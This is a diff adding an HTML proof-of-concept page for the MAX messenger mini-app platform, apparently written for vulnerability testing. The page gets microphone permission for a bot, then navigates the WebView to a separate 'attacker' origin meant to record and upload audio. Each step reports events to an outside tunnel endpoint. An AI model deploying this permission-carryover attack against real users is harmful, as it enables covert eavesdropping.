@@ -1,0 +1,197 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>MAX test — страница бота (ТОЛЬКО МИКРОФОН, origin A)</title>
+  <script src="https://st.max.ru/js/max-web-app.js"></script>
+  <style>
+    body { font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif; padding: 16px; line-height: 1.35; }
+    h1 { font-size: 19px; margin: 0 0 12px; }
+    code { background: #f1f1f1; padding: 1px 4px; border-radius: 4px; word-break: break-all; }
+    .card { border: 1px solid #ddd; border-radius: 10px; padding: 12px; margin: 12px 0; }
+    .warn { background: #fff3cd; border: 1px solid #ffd966; border-radius: 8px; padding: 10px; margin: 10px 0; }
+    .ok { color: #116b2f; font-weight: 700; }
+    .err { color: #a40000; font-weight: 700; }
+    button { display: block; width: 100%; padding: 12px; margin: 10px 0; font-size: 15px; border-radius: 10px; border: 0; background: #2b6cff; color: #fff; font-weight: 600; }
+    button.secondary { background: #4b5563; }
+    button:disabled { opacity: .5; }
+    pre { background: #f7f7f7; border-radius: 8px; padding: 10px; white-space: pre-wrap; word-break: break-word; font-size: 12px; }
+    .muted { color: #666; font-size: 13px; }
+  </style>
+</head>
+<body>
+  <h1>Страница бота — origin A (ТОЛЬКО МИКРОФОН)</h1>
+  <p>Origin A: <code id="origin">?</code></p>
+  <p>Origin B (захват микрофона): <code id="attackerOrigin">?</code></p>
+  <div id="originWarning" class="warn" hidden>
+    ВНИМАНИЕ: origin A и origin B совпадают (или URL страницы B не настроен).
+  </div>
+
+  <div class="card">
+    <div>WebApp: <b id="webappStatus">проверка...</b></div>
+    <div>query_id в WebAppData: <b id="queryIdStatus">проверка...</b></div>
+    <div>WebViewHandler: <b id="wvhStatus">проверка...</b></div>
+    <div>Platform: <b id="platform">-</b></div>
+  </div>
+
+  <p class="muted">Сначала выдайте боту разрешение ТОЛЬКО на микрофон. Подтвердите в MAX и Android.</p>
+  <button id="grantBtn">1. Запросить ТОЛЬКО микрофон</button>
+  <pre id="grantStatus">Разрешение ещё не запрашивалось.</pre>
+  <div id="hint" class="warn" hidden></div>
+
+  <button id="sysSettingsBtn" class="secondary">Открыть системные настройки Android (разрешить микрофон MAX)</button>
+  <button id="maxSettingsBtn" class="secondary">Открыть настройки мини-приложения в MAX (разрешить микрофон боту)</button>
+
+  <button id="goBtn" class="secondary">2. Перейти на страницу захвата микрофона (origin B)</button>
+  <p class="muted">Страница B откроется в том же WebView. Она не подключает MAX Bridge и не знает query_id: вызовет getUserMedia({audio:true}), запишет 2 секунды в WAV и отправит на сервер проверки.</p>
+
+  <pre id="log"></pre>
+
+  <script>
+    // ================= НАСТРОЙКА =================
+    // Абсолютный HTTPS-URL страницы mic_attacker_page.html на ДРУГОМ origin.
+    // После публикации сюда подставляется htmlpreview-URL с pinned commit.
+    const ATTACKER_URL =
+      new URLSearchParams(location.search).get("attacker") ||
+      "https://htmlpreview.github.io/?https://raw.githubusercontent.com/mishakfkf-rgb/max-camera-poc/00b4f131d2cba673ac911351badb61de24458d82/mic_attacker_page.html";
+    // =============================================
+
+    const $ = (id) => document.getElementById(id);
+    const origin = location.origin;
+
+    const LOG_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/log";
+    function sendLog(event, data) {
+      const payload = JSON.stringify(Object.assign({ page: "A-mic", event: event, t: Date.now(), origin: origin }, data || {}));
+      try { console.log("[LOG]", payload); } catch (_) {}
+      try {
+        fetch(LOG_URL, {
+          method: "POST",
+          headers: { "Content-Type": "text/plain" },
+          body: payload,
+          keepalive: true
+        }).catch(function () {});
+      } catch (_) {}
+    }
+
+    $('origin').textContent = origin;
+
+    let attackerOrigin = '(некорректный URL)';
+    try { attackerOrigin = new URL(ATTACKER_URL).origin; } catch (_) {}
+    $('attackerOrigin').textContent = attackerOrigin;
+
+    const placeholder = ATTACKER_URL.includes('REPLACE_COMMIT');
+    if (placeholder || attackerOrigin === origin) {
+      $('originWarning').hidden = false;
+    }
+
+    function log(s) {
+      $('log').textContent += '[' + new Date().toLocaleTimeString() + '] ' + s + '\n';
+    }
+
+    function renderHint(info) {
+      const m = info && info.mic;
+      const el = $('hint');
+      if (!m) { el.hidden = true; return; }
+      el.hidden = false;
+      if (!m.systemAccessGranted) {
+        el.textContent = 'Микрофон: системное разрешение Android для MAX НЕ выдано. Нажмите «Открыть системные настройки Android...», разрешите микрофон, затем заново откройте мини-приложение.';
+      } else if (!m.appAccessGranted) {
+        el.textContent = 'Микрофон: системное разрешение есть, но разрешение для этого мини-приложения в MAX не выдано. Нажмите «1. Запросить ТОЛЬКО микрофон» и подтвердите.';
+      } else {
+        el.textContent = 'Микрофон: оба разрешения выданы — можно нажимать «2. Перейти на страницу захвата микрофона».';
+      }
+    }
+
+    function setWebAppStatus() {
+      const wa = window.WebApp;
+      $('webappStatus').textContent = wa ? 'есть' : 'НЕТ (страница открыта не в mini-app?)';
+      $('wvhStatus').textContent = window.WebViewHandler ? 'есть' : 'НЕТ';
+      $('wvhStatus').className = window.WebViewHandler ? 'ok' : 'err';
+      if (!wa) {
+        sendLog('A_load', { hasWebApp: false, hasWebViewHandler: !!window.WebViewHandler, hasQueryId: false });
+        return;
+      }
+      $('platform').textContent = wa.platform || '(нет)';
+      const qid = wa.initDataUnsafe && wa.initDataUnsafe.query_id;
+      $('queryIdStatus').textContent = qid ? 'есть' : 'НЕТ';
+      $('queryIdStatus').className = qid ? 'ok' : 'err';
+      log('WebApp есть; platform=' + (wa.platform || '?') + ', hasQueryId=' + !!qid);
+      sendLog('A_load', {
+        hasWebApp: true,
+        hasPermissionsManager: !!wa.PermissionsManager,
+        hasQueryId: !!qid,
+        hasWebViewHandler: !!window.WebViewHandler,
+        platform: wa.platform || null
+      });
+    }
+    setTimeout(setWebAppStatus, 50);
+
+    $('goBtn').onclick = () => {
+      if (placeholder || attackerOrigin === origin) {
+        alert('Сначала укажите в mic_bot_page.html URL страницы B на другом origin (ATTACKER_URL).');
+        return;
+      }
+      log('Переход на ' + ATTACKER_URL);
+      sendLog('A_go', { attackerUrl: ATTACKER_URL, attackerOrigin: attackerOrigin });
+      setTimeout(function () { location.href = ATTACKER_URL; }, 450);
+    };
+
+    $('grantBtn').onclick = async () => {
+      const btn = $('grantBtn');
+      const wa = window.WebApp;
+      sendLog('A_grant_click');
+      if (!wa || !wa.PermissionsManager) {
+        $('grantStatus').textContent = 'ОШИБКА: window.WebApp.PermissionsManager недоступен. Откройте страницу как мини-приложение MAX.';
+        sendLog('A_no_permissions_manager', { hasWebApp: !!wa });
+        return;
+      }
+      btn.disabled = true;
+      let stage = 'init';
+      $('grantStatus').textContent = 'Инициализация PermissionsManager...';
+      try {
+        const initInfo = await wa.PermissionsManager.init();
+        log('init: ' + JSON.stringify(initInfo));
+        sendLog('A_init_ok', { info: initInfo });
+        renderHint(initInfo);
+        $('grantStatus').textContent = 'Запрос доступа к микрофону, подтвердите в MAX и Android...\n' + JSON.stringify(initInfo, null, 2);
+        stage = 'request';
+        const info = await wa.PermissionsManager.requestAccess(['mic'], 'Тест микрофона (mic-only PoC)');
+        log('requestAccess OK (mic): ' + JSON.stringify(info));
+        sendLog('A_request_ok', { info: info });
+        renderHint(info);
+        $('grantStatus').textContent = 'РЕЗУЛЬТАТ requestAccess (mic):\n' + JSON.stringify(info, null, 2);
+      } catch (e) {
+        const err = (e && e.error) ? e.error : e;
+        log('requestAccess ERROR (mic): ' + JSON.stringify(err));
+        sendLog('A_' + stage + '_err', { error: err });
+        $('grantStatus').textContent = 'ОШИБКА requestAccess (mic):\n' + JSON.stringify(err, null, 2) +
+          '\n\nЕсли код not_inited/refused — возможно, на этом аккаунте/устройстве выключен флаг webapp-video-stream или страница открыта не как mini-app.';
+      } finally {
+        btn.disabled = false;
+      }
+    };
+
+    async function openSettings(kind) {
+      const wa = window.WebApp;
+      sendLog('A_settings_click', { kind: kind });
+      if (!wa || !wa.PermissionsManager) {
+        alert('window.WebApp.PermissionsManager недоступен');
+        return;
+      }
+      try {
+        await wa.PermissionsManager.init();
+        if (kind === 'system') await wa.PermissionsManager.openSystemSettings();
+        else await wa.PermissionsManager.openMaxSettings();
+        sendLog('A_settings_ok', { kind: kind });
+      } catch (e) {
+        const err = (e && e.error) ? e.error : e;
+        sendLog('A_settings_err', { kind: kind, error: err });
+        alert('Ошибка настроек: ' + JSON.stringify(err));
+      }
+    }
+    $('sysSettingsBtn').onclick = function () { openSettings('system'); };
+    $('maxSettingsBtn').onclick = function () { openSettings('max'); };
+  </script>
+</body>
+</html>
